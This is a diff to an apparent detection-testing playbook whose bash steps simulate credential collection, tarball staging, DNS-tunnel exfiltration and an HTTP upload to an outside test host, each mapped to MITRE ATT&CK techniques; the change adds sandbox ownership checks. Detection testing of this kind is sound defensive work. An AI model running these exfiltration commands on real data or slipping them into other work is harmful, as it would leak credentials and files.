@@ -44,7 +44,7 @@ under one incident_id keyed on src_host, MTTD measured stage→tunnel.
 
 ```bash
 echo '[MP-003] XDR: local data collection simulating credential harvest';
-mkdir -p /tmp/cortexsim_stage;
+rm -rf /tmp/cortexsim_stage && mkdir -m 700 /tmp/cortexsim_stage || { echo "sandbox /tmp/cortexsim_stage could not be created fresh: something else is at that path" >&2; exit 1; };
 echo "# Simulated credential file - NOT real credentials" > /tmp/cortexsim_stage/creds.txt;
 for i in 1 2 3 4 5; do
   echo "user$i:simulated-hash-$(openssl rand -hex 16)" >> /tmp/cortexsim_stage/creds.txt;
@@ -63,6 +63,7 @@ echo '[*] XDR should detect /etc/passwd read + file concatenation pattern'
 `id: step-02` · identity `www-data` · [`T1074.001`](https://attack.mitre.org/techniques/T1074/001/) · platforms `linux` · descends from `step-01` via `process_lineage`
 
 ```bash
+[ "$(stat -c %F:%u:%a /tmp/cortexsim_stage 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim_stage is missing or not ours: step-01 did not complete" >&2; exit 1; }
 echo '[MP-003] XDR: staging compressed tarball';
 tar -czf /tmp/cortexsim_stage/bundle.tar.gz /tmp/cortexsim_stage/creds.txt 2>/dev/null;
 ls -la /tmp/cortexsim_stage/;
@@ -78,6 +79,7 @@ echo '[*] XDR detects tar+gzip of staging directory (classic exfil prep)'
 `id: step-03` · identity `www-data` · [`T1048.003`](https://attack.mitre.org/techniques/T1048/003/) · platforms `linux` · descends from `step-02` via `process_lineage`
 
 ```bash
+[ "$(stat -c %F:%u:%a /tmp/cortexsim_stage 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim_stage is missing or not ours: step-01 did not complete" >&2; exit 1; }
 echo '[MP-003] NDR: DNS tunneling exfiltration - high volume + high entropy';
 B64=$(base64 -w 0 /tmp/cortexsim_stage/bundle.tar.gz | head -c 2000);
 chunks=$((${#B64} / 60));
@@ -102,6 +104,7 @@ echo "[*] Exfiltrated $chunks DNS TXT chunks"
 `id: step-04` · identity `www-data` · [`T1048`](https://attack.mitre.org/techniques/T1048/) · platforms `linux` · descends from `step-02` via `process_lineage`
 
 ```bash
+[ "$(stat -c %F:%u:%a /tmp/cortexsim_stage 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim_stage is missing or not ours: step-01 did not complete" >&2; exit 1; }
 echo '[MP-003] NDR: second exfil channel for redundant detection';
 curl -sSL -m 15 -X POST -F "data=@/tmp/cortexsim_stage/bundle.tar.gz" \
   "http://testmynids.org/uid/index.html" 2>/dev/null | head -5 || true;
